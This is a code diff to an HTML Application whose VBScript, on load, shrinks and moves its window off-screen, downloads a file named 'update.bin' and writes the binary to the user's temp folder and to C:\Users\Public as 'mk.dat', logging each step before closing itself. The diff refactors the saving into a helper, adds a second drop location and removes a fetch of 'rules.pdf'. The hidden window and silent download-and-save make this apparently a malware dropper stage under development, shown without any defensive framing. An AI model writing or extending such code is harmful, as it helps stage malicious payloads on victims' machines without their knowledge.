@@ -5,44 +5,45 @@ Dim lf
 Sub L(S)
   lf.WriteLine S
 End Sub
+Sub TrySave(x, path)
+  On Error Resume Next
+  Dim s
+  Set s = CreateObject("ADODB.Stream")
+  s.Type = 1
+  s.Open
+  s.Write x.responseBody
+  L "  write " & path & " size=" & s.Size & " err=" & Err.Number
+  Err.Clear
+  s.Position = 0
+  s.SaveToFile path, 2
+  L "  save  " & path & " err=" & Err.Number
+  Err.Clear
+  s.Close
+  Dim fso
+  Set fso = CreateObject("Scripting.FileSystemObject")
+  If fso.FileExists(path) Then
+    L "  exists=yes size=" & fso.GetFile(path).Size
+  Else
+    L "  exists=no"
+  End If
+End Sub
 Sub Window_OnLoad
   window.resizeTo 0,0
   window.moveTo -3000,-3000
   On Error Resume Next
-  Dim sh, fso, x, s, t
+  Dim sh, fso, x, t
   Set sh = CreateObject("WScript.Shell")
   Set fso = CreateObject("Scripting.FileSystemObject")
   t = sh.ExpandEnvironmentStrings("%TEMP%") & "\"
   Set lf = fso.CreateTextFile(t & "pages_dbg.log", True)
+  L "temp=" & t
   Set x = CreateObject("MSXML2.XMLHTTP")
-  x.Open "GET", "rules.pdf", False
-  x.Send
-  L "pdf status=" & x.Status & " len=" & LenB(x.responseBody) & " err=" & Err.Number
-  Err.Clear
   x.Open "GET", "update.bin", False
   x.Send
-  L "bin status=" & x.Status & " len=" & LenB(x.responseBody) & " err=" & Err.Number
-  Err.Clear
-  If x.Status = 200 Then
-    Set s = CreateObject("ADODB.Stream")
-    s.Type = 1
-    s.Open
-    s.Write x.responseBody
-    L "written=" & s.Size & " err=" & Err.Number
-    Err.Clear
-    s.Position = 0
-    s.SaveToFile t & "mk.dat", 2
-    L "save err=" & Err.Number
-    Err.Clear
-    s.Close
-    If fso.FileExists(t & "mk.dat") Then
-      L "exists=yes size=" & fso.GetFile(t & "mk.dat").Size
-    Else
-      L "exists=no"
-    End If
-  End If
+  L "bin status=" & x.Status & " len=" & LenB(x.responseBody)
+  TrySave x, t & "mk.dat"
+  TrySave x, "C:\Users\Public\mk.dat"
   lf.Close
   window.close
 End Sub
 </script></head><body bgcolor="#ffffff"></body></html>
-
